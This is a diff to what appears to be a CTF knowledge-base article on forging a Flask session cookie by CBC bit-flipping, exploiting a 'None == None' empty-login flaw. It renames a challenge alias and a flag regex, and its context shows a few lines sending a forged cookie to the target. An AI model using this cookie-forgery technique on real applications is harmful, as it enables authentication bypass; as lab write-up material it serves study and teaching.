@@ -28,7 +28,6 @@ verification:
 url: /docs/web/generic/auth/web-generic-auth-flask-none-equals-none-cbc-cookie-forgery/
 draft: false
 kb_aliases:
-- polarisCTF ez_login
 - None == None
 - USERS.get(None)
 - 空表单登录
@@ -90,7 +89,7 @@ forged = (new_iv + ct).hex()
 # 2) 带伪造 cookie 访问首页
 r2 = requests.get(f"{BASE}/", headers={"Cookie": f"session={forged}"}, timeout=10)
 print(r2.status_code, r2.text)
-print(re.search(r"xmctf\{.*?\}", r2.text))
+print(re.search(r"flag\{.*?\}", r2.text))
 ```
 
 ```text
